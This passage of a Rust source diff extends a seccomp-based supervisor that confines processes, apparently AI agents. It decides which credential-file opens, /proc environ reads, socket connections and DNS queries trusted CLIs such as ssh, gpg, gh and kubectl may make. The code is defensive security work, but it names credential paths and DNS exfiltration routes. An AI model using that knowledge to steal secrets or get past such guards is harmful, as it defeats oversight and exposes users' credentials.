+                return matches!(subcmd, Some("encrypt" | "encrypt_string" | "rekey"));
+            }
+
+            if matches!(base0, "terraform" | "tofu") {
+                let mut i = 1usize;
+                while i < argv.len() {
+                    let a = argv[i].as_str();
+                    if a == "-chdir" {
+                        i += 2;
+                        continue;
+                    }
+                    if a.starts_with('-') {
+                        i += 1;
+                        continue;
+                    }
+                    return matches!(
+                        a,
+                        "plan"
+                            | "apply"
+                            | "validate"
+                            | "refresh"
+                            | "init"
+                            | "providers"
+                            | "fmt"
+                            | "version"
+                    );
+                }
+            }
+
+            false
+        }
+
+        fn is_clean_opaque_devops_runner(&self, pid: u32) -> bool {
+            let sup_pid = std::process::id();
+            let mut cur = pid;
+            for hop in 0..=6 {
+                if cur <= 1 || cur == sup_pid {
+                    break;
+                }
+                if !Self::clean_proc_env_safe(cur) {
+                    return false;
+                }
+                if let Some(argv) = self.read_live_child_argv(cur)
+                    && Self::argv_is_opaque_devops_runner(&argv)
+                {
+                    return true;
+                }
+                if hop == 6 {
+                    break;
+                }
+                let Some(ppid) = Self::read_proc_ppid(cur) else {
+                    break;
+                };
+                cur = ppid;
+            }
+            false
+        }
+
         fn docker_readonly_client(&self, pid: u32, trusted_cli: Option<&str>) -> bool {
             if !matches!(trusted_cli, Some("docker" | "podman")) {
                 return false;
@@ -1879,7 +2706,7 @@ mod linux {
             let Some(argv) = self.read_live_child_argv(pid) else {
                 return false;
             };
-            docker_readonly_argv_allowed(&argv, self.allow_gpg_signing)
+            docker_readonly_argv_allowed(&argv, self.untainted_session)
                 && self.child_has_unmodified_loader_and_maps(pid)
         }
 
@@ -1890,7 +2717,106 @@ mod linux {
             let Some(argv) = self.read_live_child_argv(pid) else {
                 return false;
             };
-            ssh_client_argv_safe(&argv) && self.child_has_unmodified_loader_and_maps(pid)
+            ssh_client_argv_safe(&argv, self.untainted_session)
+                && self.child_has_unmodified_loader_and_maps(pid)
+        }
+
+        fn ps_proc_environ_allowed(&self, pid: u32, trusted_cli: Option<&str>) -> bool {
+            match trusted_cli {
+                Some("pgrep" | "pkill" | "pidof" | "htop" | "top") => {
+                    self.child_has_unmodified_loader_and_maps(pid)
+                }
+                Some("ps") => {
+                    self.read_live_child_argv(pid)
+                        .is_some_and(|argv| ps_argv_safe_no_environ_dump(&argv))
+                        && self.child_has_unmodified_loader_and_maps(pid)
+                }
+                _ => false,
+            }
+        }
+
+        fn tsh_or_kube_runtime_config_allowed(
+            &self,
+            pid: u32,
+            trusted_cli: Option<&str>,
+            proc_normalized: &str,
+            lex_joined: &str,
+            write_intent: bool,
+        ) -> bool {
+            let lower_proc = proc_normalized.to_ascii_lowercase();
+            let lower_lex = lex_joined.to_ascii_lowercase();
+            match trusted_cli {
+                Some("kubectl" | "helm") => {
+                    if !write_intent {
+                        return false;
+                    }
+                    // Allow verified `kubectl`/`helm` to write API discovery/HTTP schema cache under
+                    // `~/.kube/cache/` or `~/.cache/helm/` (never `~/.kube/config`).
+                    let is_kube_cache = |s: &str| {
+                        (s.contains("/.kube/cache/") || s.contains("/.cache/helm/"))
+                            && !s.contains("/.kube/cache/oidc-login")
+                    };
+                    is_kube_cache(&lower_proc)
+                        && is_kube_cache(&lower_lex)
+                        && self.child_has_unmodified_loader_and_maps(pid)
+                }
+                Some("tsh") => {
+                    if !self.child_has_unmodified_loader_and_maps(pid) {
+                        return false;
+                    }
+                    let safe_argv = self.untainted_session
+                        || self.read_live_child_argv(pid).is_some_and(|argv| {
+                            tsh_argv_safe_kube_or_readonly(&argv)
+                        });
+                    if !safe_argv {
+                        return false;
+                    }
+                    if !write_intent {
+                        let is_tsh_read = |s: &str| s.contains("/.tsh/") || s.contains("/.kube/");
+                        is_tsh_read(&lower_proc) || is_tsh_read(&lower_lex)
+                    } else {
+                        let is_tsh_lock_or_clean_cache = |s: &str| {
+                            s.contains("/.tsh/bin/")
+                                || (self.untainted_session && s.contains("/.tsh/keys/"))
+                        };
+                        is_tsh_lock_or_clean_cache(&lower_proc)
+                            && is_tsh_lock_or_clean_cache(&lower_lex)
+                    }
+                }
+                _ => false,
+            }
+        }
+
+        fn gh_keyring_client(&self, pid: u32, trusted_cli: Option<&str>) -> bool {
+            if !matches!(trusted_cli, Some("gh" | "glab")) {
+                return false;
+            }
+            let Some(argv) = self.read_live_child_argv(pid) else {
+                return false;
+            };
+            if !gh_keyring_argv_allowed(
+                trusted_cli,
+                &argv,
+                self.untainted_session,
+                &self.policy,
+            ) {
+                return false;
+            }
+            let expected_proxy = self.net.lock().ok().and_then(|n| {
+                if n.allow_all_net {
+                    None
+                } else {
+                    Some(format!("http://{}", n.proxy_addr))
+                }
+            });
+            let Ok(env) = fs::read(format!("/proc/{pid}/environ")) else {
+                return false;
+            };
+            if !gh_keyring_env_allowed(&env, expected_proxy.as_deref(), self.untainted_session) {
+                return false;
+            }
+            fs::read_to_string(format!("/proc/{pid}/maps"))
+                .is_ok_and(|maps| gpg_maps_allowed(&maps))
         }
 
         /// True when `pid` is a trusted gpg client whose live argv only signs/verifies/lists.
@@ -1981,6 +2907,23 @@ mod linux {
             );
         }
 
+        fn ssh_control_mux_or_known_hosts_allowed(
+            &self,
+            pid: u32,
+            trusted_cli: Option<&str>,
+            resolved_str: &str,
+        ) -> bool {
+            if !matches!(trusted_cli, Some("ssh" | "scp" | "sftp")) {
+                return false;
+            }
+            if !is_ssh_known_hosts_or_control_mux_path(&resolved_str.to_ascii_lowercase()) {
+                return false;
+            }
+            self.read_live_child_argv(pid)
+                .is_some_and(|argv| ssh_client_argv_safe(&argv, self.untainted_session))
+                && self.child_has_unmodified_loader_and_maps(pid)
+        }
+
         fn check_and_handle_path_mutation(
             &self,
             listener_fd: RawFd,
@@ -1995,6 +2938,14 @@ mod linux {
             }
             let (resolved, child_cwd) = resolve_child_path(notif.pid, dirfd, &raw_path);
             let resolved_str = resolved.to_string_lossy();
+            let child_exe = self.trusted_exes.classify_child(notif.pid);
+            if self.ssh_control_mux_or_known_hosts_allowed(
+                notif.pid,
+                child_exe.trusted_cli.as_deref(),
+                &resolved_str,
+            ) {
+                return Ok(());
+            }
             if (matches_persistence_write_path_with_cwd(&resolved_str, Some(&child_cwd))
                 || matches_persistence_write_path_with_cwd(&raw_path, Some(&child_cwd)))
                 && !self.path_granted(&resolved_str, &raw_path, true)
@@ -2036,10 +2987,19 @@ mod linux {
             if let Some(why) = blocked {
                 let trusted_cli = self.trusted_exes.classify_child(pid).trusted_cli;
                 let cli_ref = trusted_cli.as_deref();
-                if (is_gpg_signing_socket(&display_path) && self.gpg_signing_client(pid, cli_ref))
+                let clean_user_keyring_or_agent = self.is_clean_integrity_only_mode()
+                    && !is_container_runtime_socket(why)
+                    && (is_gpg_signing_socket(&display_path)
+                        || is_ssh_agent_socket_reason(why)
+                        || is_user_dbus_session_socket(&display_path, unsafe { libc::geteuid() }));
+                if clean_user_keyring_or_agent
+                    || (is_gpg_signing_socket(&display_path)
+                        && self.gpg_signing_client(pid, cli_ref))
                     || (is_container_runtime_socket(why)
                         && self.docker_readonly_client(pid, cli_ref))
                     || (is_ssh_agent_socket_reason(why) && self.ssh_agent_client(pid, cli_ref))
+                    || (is_user_dbus_session_socket(&display_path, unsafe { libc::geteuid() })
+                        && self.gh_keyring_client(pid, cli_ref))
                 {
                     blocked = None;
                 }
@@ -2161,13 +3121,20 @@ mod linux {
                         return;
                     }
                 } else if let Some(why) =
-                    matches_credential_path(&lex_resolved, Some(&child_cwd), &self.policy)
-                        .or_else(|| {
-                            matches_credential_path(&lex_raw, Some(&child_cwd), &self.policy)
-                        })
-                        .or_else(|| {
-                            matches_credential_path(&raw_path, Some(&child_cwd), &self.policy)
-                        })
+                    matches_credential_path(&lex_resolved, Some(&child_cwd), &self.policy).or_else(
+                        || {
+                            (raw_path.starts_with('/') || dirfd == libc::AT_FDCWD).then(|| {
+                                matches_credential_path(&lex_raw, Some(&child_cwd), &self.policy)
+                                    .or_else(|| {
+                                        matches_credential_path(
+                                            &raw_path,
+                                            Some(&child_cwd),
+                                            &self.policy,
+                                        )
+                                    })
+                            })?
+                        },
+                    )
                 {
                     let reason = format!(
                         "agent-taint (runtime): BLOCKED `{op_name}` on credential path ({why}: `{lex_resolved}`)"
@@ -2193,9 +3160,29 @@ mod linux {
             flags: i32,
             can_addfd: bool,
         ) {
+            let acc_mode = flags & libc::O_ACCMODE;
+            let write_intent = acc_mode == libc::O_WRONLY
+                || acc_mode == libc::O_RDWR
+                || (flags & (libc::O_CREAT | libc::O_TRUNC | libc::O_APPEND)) != 0;
+
             let raw_path = match read_child_cstring(notif.pid, path_ptr, 4096) {
                 Ok(s) => s,
                 Err(errno) => {
+                    if !write_intent
+                        && matches!(errno, libc::EACCES | libc::EPERM)
+                        && is_verified_system_browser_sandbox_helper(notif.pid)
+                    {
+                        if notif_id_valid(listener_fd, notif.id) {
+                            send_resp(
+                                listener_fd,
+                                notif.id,
+                                0,
+                                0,
+                                SECCOMP_USER_NOTIF_FLAG_CONTINUE,
+                            );
+                        }
+                        return;
+                    }
                     send_resp(listener_fd, notif.id, 0, -errno, 0);
                     return;
                 }
@@ -2204,16 +3191,21 @@ mod linux {
                 return;
             }
 
-            let acc_mode = flags & libc::O_ACCMODE;
-            let write_intent = acc_mode == libc::O_WRONLY
-                || acc_mode == libc::O_RDWR
-                || (flags & (libc::O_CREAT | libc::O_TRUNC | libc::O_APPEND)) != 0;
-
-            let (resolved, child_cwd) = resolve_child_path(notif.pid, dirfd, &raw_path);
+            let (resolved, lex_joined_buf, child_cwd) =
+                resolve_child_path_with_lexical(notif.pid, dirfd, &raw_path);
             let resolved_str = resolved.to_string_lossy();
+            let lex_joined = normalize_lexical_path(&lex_joined_buf.to_string_lossy());
             let child_exe = self.trusted_exes.classify_child(notif.pid);
 
+            let is_ssh_mux_or_known_hosts = write_intent
+                && self.ssh_control_mux_or_known_hosts_allowed(
+                    notif.pid,
+                    child_exe.trusted_cli.as_deref(),
+                    &resolved_str,
+                );
+
             if write_intent
+                && !is_ssh_mux_or_known_hosts
                 && (matches_persistence_write_path_with_cwd(&resolved_str, Some(&child_cwd))
                     || matches_persistence_write_path_with_cwd(&raw_path, Some(&child_cwd)))
                 && child_exe.trusted_guard.is_none()
@@ -2243,49 +3235,134 @@ mod linux {
             let is_proc_environ = proc_normalized.starts_with("/proc/")
                 && (proc_normalized.ends_with("/environ")
                     || lex_resolved.ends_with("/environ"));
-            let proc_env_blocked = is_proc_environ
-                && !matches!(
-                    child_exe.trusted_cli.as_deref(),
-                    Some("ps" | "pgrep" | "pkill" | "pidof" | "htop" | "top")
-                );
+            let is_pid1_container_probe = !write_intent
+                && notif.pid != 1
+                && (proc_normalized == "/proc/1/environ" || lex_resolved == "/proc/1/environ");
+            // Directory listing opens (`O_DIRECTORY` / `readdir` during `find`, `fd`, `rg`) only
+            // enumerate filenames and never read secret file bytes.
+            let is_readonly_dir_open = !write_intent
+                && !is_proc_environ
+                && ((flags & libc::O_DIRECTORY) != 0
+                    || fs::symlink_metadata(&resolved).is_ok_and(|m| m.is_dir()));
 
-            if proc_env_blocked {
-                let reason = format!(
-                    "agent-taint (runtime): BLOCKED read of `{raw_path}` (process environment)"
-                );
-                self.record_runtime_block(None, &reason, Some(raw_path.clone()));
-                if !self.audit_only {
-                    send_resp(listener_fd, notif.id, 0, -libc::EACCES, 0);
-                    return;
+            if is_pid1_container_probe {
+                // Standard Linux runtimes and test suites probe `/proc/1/environ` to detect
+                // container markers (`container=docker`/`podman`); pass straight to kernel
+                // without logging a false-positive DENY block.
+            } else if is_proc_environ {
+                if !self.ps_proc_environ_allowed(notif.pid, child_exe.trusted_cli.as_deref()) {
+                    let reason = format!(
+                        "agent-taint (runtime): BLOCKED read of `{raw_path}` (process environment)"
+                    );
+                    self.record_runtime_block(None, &reason, Some(raw_path.clone()));
+                    if !self.audit_only {
+                        send_resp(listener_fd, notif.id, 0, -libc::EACCES, 0);
+                        return;
+                    }
                 }
-            } else if let Some(why) =
-                matches_credential_path(&proc_normalized, Some(&child_cwd), &self.policy)
-                    .or_else(|| matches_credential_path(&lex_raw, Some(&child_cwd), &self.policy))
-                    .or_else(|| {
-                        matches_credential_path(&raw_path, Some(&child_cwd), &self.policy)
-                    })
-                && !client_allowed_own_config(
+            } else if !is_readonly_dir_open
+                && !is_ssh_mux_or_known_hosts
+                && let Some(why) =
+                matches_credential_path(&proc_normalized, Some(&child_cwd), &self.policy).or_else(
+                    || {
+                        (raw_path.starts_with('/') || dirfd == libc::AT_FDCWD).then(|| {
+                            matches_credential_path(&lex_raw, Some(&child_cwd), &self.policy)
+                                .or_else(|| {
+                                    matches_credential_path(
+                                        &raw_path,
+                                        Some(&child_cwd),
+                                        &self.policy,
+                                    )
+                                })
+                        })?
+                    },
+                )
+                && !client_allowed_own_config_or_symlink(
                     child_exe.trusted_cli.as_deref(),
                     &proc_normalized,
+                    &lex_joined,
                     write_intent,
-                    self.allow_gpg_signing
+                    self.untainted_session
                         && (matches!(child_exe.trusted_cli.as_deref(), Some("ssh" | "scp" | "sftp"))
                             .then(|| self.ssh_agent_client(notif.pid, child_exe.trusted_cli.as_deref()))
                             .unwrap_or_else(|| self.child_has_unmodified_loader_and_maps(notif.pid))),
                 )
+                && !self.tsh_or_kube_runtime_config_allowed(
+                    notif.pid,
+                    child_exe.trusted_cli.as_deref(),
+                    &proc_normalized,
+                    &lex_joined,
+                    write_intent,
+                )
                 && !self.path_granted(&proc_normalized, &raw_path, write_intent)
-                && !(gpg_home_path_allowed(&proc_normalized, write_intent)
-                    && gpg_home_path_allowed(&lex_resolved, write_intent)
+                && !(((gpg_home_path_allowed(&proc_normalized, write_intent)
+                    && gpg_home_path_allowed(&lex_resolved, write_intent))
+                    || (!write_intent
+                        && gpg_home_path_allowed(&lex_joined, write_intent)
+                        && is_safe_symlinked_own_config_target(&proc_normalized)))
                     && self.gpg_signing_client(notif.pid, child_exe.trusted_cli.as_deref()))
             {
-                self.hint_path(&proc_normalized, write_intent);
-                let reason = format!(
-                    "agent-taint (runtime): BLOCKED credential open ({why}: `{proc_normalized}`)"
-                );
-                self.record_runtime_block(None, &reason, Some(raw_path.clone()));
-                if !self.audit_only {
-                    send_resp(listener_fd, notif.id, 0, -libc::EACCES, 0);
-                    return;
+                let lower_cred = proc_normalized.to_ascii_lowercase();
+                if !write_intent
+                    && self.is_clean_integrity_only_mode()
+                    && !Self::is_guard_or_system_secret_path(&lower_cred)
+                {
+                    // Clean-session integrity-only supervision: allow normal developer CLIs and
+                    // test runners to open configs/keyrings read-only, while transitioning the
+                    // session to `SecretsOnly` when a non-opaque reader opens a credential file.
+                    let is_opaque_transport_cli = (matches!(
+                        child_exe.trusted_cli.as_deref(),
+                        Some(
+                            "gh"
+                                | "glab"
+                                | "kubectl"
+                                | "helm"
+                                | "tsh"
+                                | "ssh"
+                                | "scp"
+                                | "sftp"
+                                | "git"
+                                | "gpg"
+                                | "gpg2"
+                                | "gpgv"
+                                | "docker"
+                                | "podman"
+                                | "cargo"
+                                | "npm"
+                                | "pnpm"
+                                | "yarn"
+                        )
+                    ) && self.child_has_unmodified_loader_and_maps(notif.pid))
+                        || self.is_clean_opaque_devops_runner(notif.pid);
+                    if !is_opaque_transport_cli
+                        && self
+                            .clean_secret_opens
+                            .lock()
+                            .is_ok_and(|mut seen| seen.insert(proc_normalized.clone()))
+                    {
+                        crate::state::record_runtime_secret_open(
+                            &self.state_dir,
+                            &self.session_id,
+                            &proc_normalized,
+                        );
+                    }
+                } else {
+                    let is_tainted_ssh_default_key_probe = !write_intent
+                        && matches!(child_exe.trusted_cli.as_deref(), Some("ssh" | "scp" | "sftp"))
+                        && self.ssh_agent_client(notif.pid, child_exe.trusted_cli.as_deref())
+                        && (proc_normalized.contains("/.ssh/id_")
+                            || lex_joined.contains("/.ssh/id_"));
+                    if !is_tainted_ssh_default_key_probe {
+                        self.hint_path(&proc_normalized, write_intent);
+                        let reason = format!(
+                            "agent-taint (runtime): BLOCKED credential open ({why}: `{proc_normalized}`)"
+                        );
+                        self.record_runtime_block(None, &reason, Some(raw_path.clone()));
+                    }
+                    if !self.audit_only {
+                        send_resp(listener_fd, notif.id, 0, -libc::EACCES, 0);
+                        return;
+                    }
                 }
             }
 
@@ -2610,8 +3687,13 @@ mod linux {
             if !notif_id_valid(listener_fd, notif.id) {
                 return;
             }
-            if let Some(why) =
-                evaluate_runtime_exec_argv(&resolved_str, &argv, Some(&child_cwd), &self.policy)
+            if let Some(why) = evaluate_runtime_exec_argv_for_session(
+                &resolved_str,
+                &argv,
+                Some(&child_cwd),
+                &self.policy,
+                self.untainted_session && !self.policy.effective_mode().is_stateless_lockdown(),
+            ) && !crate::state::grant_allows_runtime_reason(&self.session_grants, &why)
             {
                 let reason = format!("agent-taint (runtime): BLOCKED ({why})");
                 let detail = if argv.len() > 1 {
@@ -2630,7 +3712,12 @@ mod linux {
             }
         }
 
-        fn check_dns_packet(&self, dst: SocketAddr, pkt: &[u8], proto: &str) -> Result<(), i32> {
+        pub(super) fn check_dns_packet(
+            &self,
+            dst: SocketAddr,
+            pkt: &[u8],
+            proto: &str,
+        ) -> Result<bool, i32> {
             let (allow_all, is_sys_dns, patterns) = {
                 let Ok(n) = self.net.lock() else {
                     return Err(libc::EACCES);
@@ -2642,7 +3729,7 @@ mod linux {
                 )
             };
             if allow_all {
-                return Ok(());
+                return Ok(true);
             }
             if !is_sys_dns {
                 let host_str = dst.ip().to_string();
@@ -2651,14 +3738,14 @@ mod linux {
                 );
                 self.record_runtime_block(Some(host_str), &reason, None);
                 return if self.audit_only {
-                    Ok(())
+                    Ok(false)
                 } else {
                     Err(libc::EACCES)
                 };
             }
             let Some(qname) = parse_dns_query_qname(pkt) else {
                 return if self.audit_only {
-                    Ok(())
+                    Ok(false)
                 } else {
                     Err(libc::EACCES)
                 };
@@ -2683,14 +3770,19 @@ mod linux {
                         }
                     }
                 }
-                Ok(())
+                Ok(true)
+            } else if crate::policy::is_safe_single_label_hostname(&qname) {
+                // Single-label query (`wg-node1`) to a verified system DNS server cannot reach
+                // an external attacker's authoritative nameserver; permit the lookup without
+                // opening unallowlisted TCP/UDP `connect()` to the returned IP.
+                Ok(false)
             } else {
                 let reason = format!(
                     "agent-taint (runtime): BLOCKED {proto} DNS resolution/query for unallowlisted host `{qname}`"
                 );
                 self.record_runtime_block(Some(qname), &reason, None);
                 if self.audit_only {
-                    Ok(())
+                    Ok(false)
                 } else {
                     Err(libc::EACCES)
                 }
@@ -2728,7 +3820,7 @@ mod linux {
             //      exfiltration via `dig +tcp @127.0.0.53` or direct TCP `:53` cannot bypass QNAME checks.
             if dst.port() == 53 {
                 if let Some(pkt) = udp_payload {
-                    return self.check_dns_packet(dst, pkt, "UDP");
+                    return self.check_dns_packet(dst, pkt, "UDP").map(|_| ());
                 }
                 let reason = format!(
                     "agent-taint (runtime): BLOCKED uninspected DNS connection to `{ip_str}:53`"
@@ -3246,7 +4338,7 @@ mod linux {
             .effective_for_cwd_and_skills(opts.cwd.to_str(), &active_skills);
         let audit_only = opts.audit_only || eff.effective_mode() == PolicyMode::Audit;
 
-        let mut allowed_patterns = eff.allowed_hosts.clone();
+        let mut allowed_patterns = eff.all_allowed_egress_hosts();
         for h in opts.extra_allow_hosts {
             if !allowed_patterns.contains(h) {
                 allowed_patterns.push(h.clone());
@@ -3288,319 +4380,481 @@ mod linux {
         let trusted_exes = TrustedExeRegistry::capture(opts.cwd);
         let ssh_auth_socks = capture_ssh_auth_socks();
 
-        // Start `LocalEgressProxy` and `LocalDnsProxy` in the supervisor process BEFORE forking so
-        // their listener/forwarder threads never inherit the child's seccomp filter!
-        let proxy = LocalEgressProxy::start(allowed_patterns.clone())
-            .context("starting local egress proxy for runtime supervisor")?;
-        let proxy_addr = proxy.local_addr();
-        let proxy_url = proxy.proxy_url();
-        let dns_proxy = LocalDnsProxy::start()
-            .context("starting local UDP/TCP DNS proxy for runtime supervisor")?;
-        let dns_proxy_v4 = dns_proxy.v4_addr;
-        let dns_proxy_v6 = dns_proxy.v6_addr;
-        let dns_tcp_proxy_v4 = dns_proxy.tcp_v4_addr;
-        let dns_tcp_proxy_v6 = dns_proxy.tcp_v6_addr;
-
-        let filter = build_seccomp_filter();
-        let c_prog = CString::new(opts.cmd[0].as_str())
-            .context("command name contains interior NUL byte")?;
-        let c_args: Vec<CString> = opts
-            .cmd
-            .iter()
-            .map(|a| CString::new(a.as_str()).context("command argument contains interior NUL byte"))
-            .collect::<Result<_>>()?;
-        let mut c_arg_ptrs: Vec<*const libc::c_char> = c_args.iter().map(|s| s.as_ptr()).collect();
-        c_arg_ptrs.push(std::ptr::null());
-
-        let cwd_cstr = CString::new(opts.cwd.as_os_str().as_bytes())
-            .context("cwd path contains interior NUL byte")?;
-        let proxy_url_cstr = CString::new(proxy_url.as_str()).unwrap();
-        let no_proxy_cstr = c"localhost,127.0.0.1,::1";
-
-        let mut c2p_pipe = [-1, -1];
-        let mut p2c_pipe = [-1, -1];
-        if unsafe { libc::pipe2(c2p_pipe.as_mut_ptr(), libc::O_CLOEXEC) } != 0 {
+        // Fork a dedicated supervisor keeper process BEFORE starting multi-threaded proxies or
+        // `bg_handle` so `fork()` runs in a strictly single-threaded process.
+        // Why: if the supervised shell spawns a backgrounded subshell or daemon (`cmd &`) and exits,
+        // closing `listener_fd` immediately would mark the kernel seccomp filter `SECCOMP_NOTIFY_DEAD`
+        // and cause every subsequent `openat` in the surviving background process tree to fail with
+        // `-ESRCH` ("Error 3: No such process"). With this split:
+        //   - When no backgrounded descendants outlive `pid` (`POLLHUP` on `listener_fd`), the
+        //     keeper drains blocked hosts, sends `[1, code]`, and exits immediately (reaped synchronously).
+        //   - When backgrounded descendants still hold the seccomp filter (`!POLLHUP`), the keeper
+        //     detaches its stdio to `/dev/null`, sends `[3, code]` so the outer CLI returns immediately
+        //     to the harness without holding stdout/stderr pipes open, and keeps `listener_fd` + proxies
+        //     alive until the kernel signals `POLLHUP` (all filtered descendants have exited).
+        let mut sup_pipe = [-1, -1];
+        if unsafe { libc::pipe2(sup_pipe.as_mut_ptr(), libc::O_CLOEXEC) } != 0 {
             bail!("pipe2 failed: {}", std::io::Error::last_os_error());
         }
-        if unsafe { libc::pipe2(p2c_pipe.as_mut_ptr(), libc::O_CLOEXEC) } != 0 {
+        let sup_pid = unsafe { libc::fork() };
+        if sup_pid < 0 {
             unsafe {
-                libc::close(c2p_pipe[0]);
-                libc::close(c2p_pipe[1]);
-            }
-            bail!("pipe2 failed: {}", std::io::Error::last_os_error());
-        }
-
-        let pid = unsafe { libc::fork() };
-        if pid < 0 {
-            unsafe {
-                libc::close(c2p_pipe[0]);
-                libc::close(c2p_pipe[1]);
-                libc::close(p2c_pipe[0]);
-                libc::close(p2c_pipe[1]);
+                libc::close(sup_pipe[0]);
+                libc::close(sup_pipe[1]);
             }
             bail!("fork failed: {}", std::io::Error::last_os_error());
         }
-
-        if pid == 0 {
-            // --- Child process ---
-            // Note: after `SYS_seccomp` installs our filter, ONLY use syscalls not intercepted by
-            // the filter (`write`, `read`, `close`, `execve`, `_exit`) — never `sendmsg`!
+        if sup_pid > 0 {
             unsafe {
-                libc::close(c2p_pipe[0]);
-                libc::close(p2c_pipe[1]);
-                let _ = libc::chdir(cwd_cstr.as_ptr());
-
-                if !opts.allow_all_net {
-                    for k in [
-                        c"HTTP_PROXY",
-                        c"HTTPS_PROXY",
-                        c"ALL_PROXY",
-                        c"http_proxy",
-                        c"https_proxy",
-                        c"all_proxy",
-                    ] {
-                        libc::setenv(k.as_ptr(), proxy_url_cstr.as_ptr(), 1);
-                    }
-                    libc::setenv(c"NO_PROXY".as_ptr(), no_proxy_cstr.as_ptr(), 1);
-                    libc::setenv(c"no_proxy".as_ptr(), no_proxy_cstr.as_ptr(), 1);
-                }
-
-                if libc::prctl(libc::PR_SET_NO_NEW_PRIVS, 1, 0, 0, 0) != 0 {
-                    let err = (*libc::__errno_location()).max(1);
-                    let msg = (-err).to_ne_bytes();
-                    let _ = libc::write(c2p_pipe[1], msg.as_ptr() as *const libc::c_void, 4);
-                    libc::_exit(126);
-                }
-
-                let fprog = SockFprog {
-                    len: filter.len() as u16,
-                    filter: filter.as_ptr(),
+                libc::close(sup_pipe[1]);
+            }
+            let mut msg = [0u8; 2];
+            let mut got = 0usize;
+            while got < 2 {
+                let n = unsafe {
+                    libc::read(
+                        sup_pipe[0],
+                        msg[got..].as_mut_ptr() as *mut libc::c_void,
+                        2 - got,
+                    )
                 };
-                let listener_fd = libc::syscall(
-                    libc::SYS_seccomp,
-                    SECCOMP_SET_MODE_FILTER as libc::c_ulong,
-                    SECCOMP_FILTER_FLAG_NEW_LISTENER,
-                    &fprog as *const SockFprog as libc::c_ulong,
-                );
-                if listener_fd < 0 {
-                    let err = (*libc::__errno_location()).max(1);
-                    let msg = (-err).to_ne_bytes();
-                    let _ = libc::write(c2p_pipe[1], msg.as_ptr() as *const libc::c_void, 4);
-                    libc::_exit(126);
-                }
-                let lfd = listener_fd as i32;
-                let msg = lfd.to_ne_bytes();
-                if libc::write(c2p_pipe[1], msg.as_ptr() as *const libc::c_void, 4) != 4 {
-                    libc::close(lfd);
-                    libc::_exit(126);
-                }
-                libc::close(c2p_pipe[1]);
-
-                let mut ack = [0u8; 1];
-                if libc::read(p2c_pipe[0], ack.as_mut_ptr() as *mut libc::c_void, 1) != 1
-                    || ack[0] != 1
-                {
-                    libc::close(lfd);
-                    libc::close(p2c_pipe[0]);
-                    libc::_exit(126);
-                }
-                libc::close(lfd);
-                libc::close(p2c_pipe[0]);
-
-                libc::execvp(c_prog.as_ptr(), c_arg_ptrs.as_ptr());
-                let err = *libc::__errno_location();
-                if err == libc::ENOENT {
-                    libc::_exit(127);
-                }
-                libc::_exit(126);
-            }
-        }
-
-        unsafe {
-            libc::close(c2p_pipe[1]);
-            libc::close(p2c_pipe[0]);
-        }
-        let mut fd_msg = [0u8; 4];
-        let n_read = unsafe {
-            libc::read(
-                c2p_pipe[0],
-                fd_msg.as_mut_ptr() as *mut libc::c_void,
-                fd_msg.len(),
-            )
-        };
-        unsafe {
-            libc::close(c2p_pipe[0]);
-        }
-        if n_read != 4 {
-            unsafe {
-                libc::close(p2c_pipe[1]);
-                let mut st = 0;
-                let _ = libc::waitpid(pid, &mut st, 0);
-            }
-            bail!("child exited before installing seccomp_unotify listener");
-        }
-        let child_val = i32::from_ne_bytes(fd_msg);
-        if child_val < 0 {
-            let errno = -child_val;
-            unsafe {
-                libc::close(p2c_pipe[1]);
-                let mut st = 0;
-                let _ = libc::waitpid(pid, &mut st, 0);
-            }
-            if errno == libc::EBUSY {
-                bail!(
-                    "seccomp_unotify listener busy (EBUSY): an outer seccomp_unotify supervisor is already active in this container/sandbox"
-                );
-            }
-            bail!(
-                "installing seccomp_unotify filter failed: {}",
-                std::io::Error::from_raw_os_error(errno)
-            );
-        }
-        let listener_fd = match dup_child_fd_via_pidfd(pid, child_val) {
-            Ok(fd) => fd,
-            Err(e) => {
-                let nack = [0u8];
-                unsafe {
-                    let _ = libc::write(p2c_pipe[1], nack.as_ptr() as *const libc::c_void, 1);
-                    libc::close(p2c_pipe[1]);
-                    let mut st = 0;
-                    let _ = libc::waitpid(pid, &mut st, 0);
-                }
-                bail!("failed to duplicate seccomp_unotify listener fd via pidfd_getfd: {e}");
-            }
-        };
-
-        let ctx = Arc::new(SupervisorCtx {
-            state_dir: opts.state_dir.to_path_buf(),
-            session_id: opts.session_id.unwrap_or("supervise").to_string(),
-            cwd_str: opts.cwd.to_string_lossy().into_owned(),
-            policy: eff.into_owned(),
-            audit_only,
-            trusted_exes,
-            ssh_auth_socks,
-            path_grants: opts.path_grants.to_vec(),
-            allow_gpg_signing: opts.allow_gpg_signing,
-            hinted: Mutex::new(HashSet::new()),
-            net: Mutex::new(NetState {
-                allow_all_net: opts.allow_all_net,
-                allow_loopback,
-                proxy_addr,
-                dns_proxy_v4,
-                dns_proxy_v6,
-                dns_tcp_proxy_v4,
-                dns_tcp_proxy_v6,
-                allowed_patterns,
-                static_v4: resolved_allow.ipv4,
-                static_v6: resolved_allow.ipv6,
-                cidr_v4,
-                cidr_v6,
-                dns_v4,
-                dns_v6,
-                dynamic_v4: HashSet::new(),
-                dynamic_v6: HashSet::new(),
-                redirected_dns_peers: HashMap::new(),
-                logged_blocks: HashSet::new(),
-            }),
-        });
-        dns_proxy.attach_ctx(&ctx);
-
-        let stop_bg = Arc::new(AtomicBool::new(false));
-        let stop_bg_worker = Arc::clone(&stop_bg);
-        let ctx_bg = Arc::clone(&ctx);
-        let bg_handle = thread::spawn(move || {
-            loop {
-                let mut pfd = libc::pollfd {
-                    fd: listener_fd,
-                    events: libc::POLLIN,
-                    revents: 0,
-                };
-                let prc = unsafe { libc::poll(&mut pfd, 1, 50) };
-                if prc < 0 {
+                if n < 0 {
                     let err = std::io::Error::last_os_error()
                         .raw_os_error()
-                        .unwrap_or(libc::EINVAL);
+                        .unwrap_or(0);
                     if err == libc::EINTR {
                         continue;
                     }
                     break;
                 }
-                if prc == 0 {
-                    if stop_bg_worker.load(Ordering::Acquire) {
-                        break;
-                    }
-                    continue;
+                if n == 0 {
+                    break;
                 }
-                if (pfd.revents & libc::POLLIN) == 0 {
-                    if (pfd.revents & (libc::POLLHUP | libc::POLLERR | libc::POLLNVAL)) != 0
-                        || stop_bg_worker.load(Ordering::Acquire)
-                    {
-                        break;
-                    }
-                    continue;
-                }
-                let mut notif = SeccompNotif::default();
-                let rc =
-                    unsafe { libc::ioctl(listener_fd, SECCOMP_IOCTL_NOTIF_RECV, &mut notif) };
-                if rc < 0 {
+                got += n as usize;
+            }
+            unsafe {
+                libc::close(sup_pipe[0]);
+            }
